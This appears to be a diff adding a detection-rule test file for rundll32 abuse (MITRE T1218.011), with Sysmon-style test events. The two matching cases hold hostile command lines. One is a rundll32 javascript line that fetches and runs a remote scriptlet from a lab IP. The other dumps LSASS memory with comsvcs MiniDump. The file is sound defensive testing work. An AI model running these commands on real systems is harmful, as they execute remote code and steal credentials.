@@ -1,0 +1,31 @@
+rule_id: 100503
+name: Rundll32 abuse
+technique: T1218.011
+tactic: Defense Evasion
+platform: windows
+split: dev
+log_source: Microsoft-Windows-Sysmon/Operational (EID 1)
+attack_script: attacks/windows/T1218.011-rundll32-abuse.ps1
+rule_file: rules/defense_evasion.xml
+status: drafted
+
+test_cases:
+  - name: rundll32 javascript inline
+    expect_match: true
+    expect_rule_id: 100503
+    expect_level: 10
+    event_fields:
+      win.eventdata.image: 'C:\Windows\System32\rundll32.exe'
+      win.eventdata.commandLine: 'rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";document.write();GetObject("script:http://192.168.56.99/a.sct")'
+  - name: rundll32 comsvcs MiniDump
+    expect_match: true
+    expect_rule_id: 100503
+    expect_level: 10
+    event_fields:
+      win.eventdata.image: 'C:\Windows\System32\rundll32.exe'
+      win.eventdata.commandLine: 'rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 600 C:\Temp\lsass.dmp full'
+  - name: rundll32 normal control panel (benign)
+    expect_match: false
+    event_fields:
+      win.eventdata.image: 'C:\Windows\System32\rundll32.exe'
+      win.eventdata.commandLine: 'rundll32.exe shell32.dll,Control_RunDLL sysdm.cpl'
